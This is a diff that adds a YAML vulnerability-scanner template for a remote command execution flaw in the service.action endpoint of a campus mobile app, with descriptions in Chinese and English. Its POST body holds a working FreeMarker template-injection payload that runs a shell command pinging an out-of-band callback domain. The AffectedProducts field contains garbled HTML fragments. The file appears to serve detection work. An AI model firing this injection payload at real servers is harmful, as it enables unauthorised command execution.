@@ -1,0 +1,75 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2438
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /service_transport/service.action
+    Headers: 'Content-Type: application/json'
+    PostData: |-
+      {
+      "command": "GetFZinfo",
+      "UnitCode": "<#assign ex = \"freemarker.template.utility.Execute\"?new()>${ex(\"cmd /c ping $oobDomain\")}"
+      }
+    AdditionalParams: ""
+    Remark: 探测请求：命令注入 ping/curl 反连域名（$oobDomain 由引擎注入）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    OobWaitMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - rce
+  - command-injection
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 新开普掌上校园 service.action 远程命令执行
+    Description: |-
+      新开普智慧校园体系基于业务、数据双中台理念，建立共享开放能力平台，实现能力开放和服务与数据的全生命周期治理；基于一云多端，混合云服务模式，覆盖管理、生活、教学、科研和社会化服务全场景，让师生随时随地获得资源和服务；围绕按主题建设，按场景上线，以评促建，可持续发展的路径，渐进建设全业务应用场景，让智慧校园建设更简单。
+      命令注入 ping/curl 反连域名（$oobDomain 由引擎注入），反连平台按 token 命中即判定。
+      目标无法出网或反连平台未配置时漏报（安全侧失败）。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: font style="color:rgb(77, 77, 77);"title=“/fontfont style="color:rgb(77, 77, 77);"掌上校园/fontfont style="color:rgb(77, 77,
+  en:
+    Name: serviceaction Remote Command Execution (OOB)
+    Description: |-
+      Command injection pings/curls the OOB domain ($oobDomain injected by the engine); a token callback confirms it.
+      Misses on targets without egress or when the OOB platform is not configured.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: serviceaction
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/cgbt608a4wxfgim6
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
